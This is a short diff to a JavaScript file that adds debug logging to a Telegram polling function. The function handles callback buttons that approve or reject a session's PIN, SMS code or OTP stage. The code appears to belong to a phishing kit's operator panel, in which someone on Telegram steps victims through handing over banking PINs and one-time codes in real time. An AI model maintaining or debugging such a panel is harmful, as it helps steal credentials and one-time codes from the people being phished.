@@ -109,9 +109,14 @@ document.getElementById('adminModalOverlay').addEventListener('click', function(
 
 async function tgPoll() {
     const offset = lastOffset || Number(localStorage.getItem("tg_offset") || 0);
+    console.log("Polling Telegram, offset:", offset);
     const r = await tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query",
             "message"] });
-    if (!r || !r.ok) return;
+    if (!r || !r.ok) {
+        console.log("Telegram poll failed or no result");
+        return;
+    }
+    console.log("Telegram updates:", r.result?.length || 0);
     for (const u of r.result) {
         lastOffset = u.update_id + 1;
         localStorage.setItem("tg_offset", String(lastOffset));
@@ -149,15 +154,19 @@ async function tgPoll() {
 
         let stage = null,
             label = "";
+        console.log("Action:", action, "ID:", id);
         if (action === "approve_pin") { stage = "pin_approved";
             label = "PIN approved"; } else if (action === "reject_pin") { stage = "pin_rejected";
             label = "PIN rejected"; } else if (action === "approve_sms") { stage = "sms_approved";
             label = "SMS approved"; } else if (action === "reject_sms") { stage = "sms_rejected";
             label = "SMS rejected"; } else if (action === "approve_otp") { stage = "otp_approved";
             label = "OTP approved"; } else if (action === "reject_otp") { stage = "otp_rejected";
-            label = "OTP rejected"; }
+            label = "OTP rejected"; } else {
+            console.log("Unknown action:", action);
+        }
 
         if (stage) {
+            console.log("Processing stage:", stage, "for id:", id);
             const updated = updateSession(id, { stage });
             await tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
             await tgCall("editMessageReplyMarkup", {
@@ -171,6 +180,7 @@ async function tgPoll() {
                 handleStageUpdate(updated);
             }
         } else {
+            console.log("No action for:", action, id);
             await tgCall("answerCallbackQuery", { callback_query_id: cq.id });
         }
     }
